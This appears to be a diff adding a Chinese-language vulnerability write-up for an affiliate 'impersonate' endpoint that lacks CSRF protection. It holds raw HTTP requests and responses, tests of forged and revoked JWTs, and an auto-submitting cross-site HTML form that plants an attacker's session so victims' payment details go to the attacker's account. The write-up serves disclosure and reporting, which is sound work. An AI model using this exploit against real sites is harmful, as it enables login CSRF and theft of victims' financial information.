@@ -1,0 +1,88 @@
+## 端点
+
+POST https://<AFFILIATE_HOST>/affiliate/impersonate
+用途（业务语义）：给浏览器安装联盟会话，方便 BD/客服代客登录。
+
+### 请求 A（JSON，无任何认证头）
+
+```
+POST /affiliate/impersonate HTTP/2
+Host: <AFFILIATE_HOST>
+Content-Type: application/json
+
+{"session_token":"CANARY_X","return_url":"/affiliate/stub"}
+```
+
+### 响应 A
+
+```
+HTTP/2 201
+set-cookie: affiliate_session_v4=CANARY_X; path=/affiliate; max-age=604800
+set-cookie: _<app>_flask_key_affiliate=<签名 Plug 会话，内含 session_token=CANARY_X>
+set-cookie: payment_details_reminder=true
+
+{"ok":true}
+```
+
+### 请求 B（form-urlencoded，跨站 simple form 可提交）
+
+```
+POST /affiliate/impersonate HTTP/2
+Host: <AFFILIATE_HOST>
+Content-Type: application/x-www-form-urlencoded
+
+session_token=CANARY_X&return_url=/affiliate/stub
+```
+
+→ 同样 201 {"ok":true}
+
+### 对照：同站其它写路由有 CSRF plug
+
+```
+POST /affiliate/login   (无 X-CSRF-Token) → 403 "Forbidden" (9B)
+POST /affiliate/logout  (无 X-CSRF-Token) → 403 "Forbidden" (9B)
+POST /affiliate/impersonate {"affiliate_id":1} → 400 "Bad Request" (11B)   # 说明参数解析正常，只是缺 session_token
+```
+
+结论：CSRF 保护在该应用其它写路由上存在，唯独 impersonate 路由缺失 —— 属"漏加 plug"，不是全站无 CSRF。
+
+### 下游行为（边界）
+
+```
+GET /affiliate/stub   Cookie: affiliate_session_v4=<合法 token>
+→ 302 https://<AFFILIATE_HOST>/affiliate/complete-registration      # 会话被接受
+
+GET /affiliate/stub   Cookie: affiliate_session_v4=<伪造 payload sub=admin 的 JWT，保留原 ES256 签名>
+→ 302 /affiliate/login?return_path=%2Faffiliate%2Fstub             # 下游校验签名 + DB 会话
+
+GET /affiliate/stub   Cookie: affiliate_session_v4=<已吊销的真 JWT>
+→ 302 /affiliate/login?return_path=%2Faffiliate%2Fstub             # 同上
+```
+
+因此：本缺陷 = 会话安装端点可被跨站驱动（登录 CSRF / 会话固定 / 使受害者把资料与支付信息填入攻击者账号），**不**等于任意用户冒充。
+
+### 跨站利用骨架
+
+```html
+<form id="f" action="https://<AFFILIATE_HOST>/affiliate/impersonate" method="POST">
+  <input name="session_token" value="<ATTACKER_OWN_VALID_TOKEN>">
+  <input name="return_url" value="/affiliate/stub">
+</form>
+<script>document.getElementById('f').submit()</script>
+```
+
+受害者浏览器此后带 affiliate_session_v4=<ATTACKER_TOKEN>（path=/affiliate，有效期 7 天）访问联盟后台，界面看似官方域，其后续填写的注册资料、收款/支付信息会写入攻击者账号。
+
+### 判据 / 失败原因
+
+| 现象 | 含义 |
+|---|---|
+| 201 + 两条 set-cookie + {"ok":true}，两种 CT 都通 | 缺陷成立（登录 CSRF / 会话固定） |
+| 403 Forbidden | 该部署已给此路由补 CSRF plug |
+| 400 Bad Request | 参数名不同，按前端 JS 字段改名（affiliate_id / affiliate_token） |
+| cookie 装入后仍 302 login | 下游鉴权正常，只能记会话安装语义缺陷 |
+
+### 写报告时的措辞
+
+medium：无认证、无 CSRF 校验、跨站可提交、cookie 被服务端接受为会话标识。
+不要写成"任意账号接管/冒充"——伪造与吊销 token 均被下游拦下，已验证。
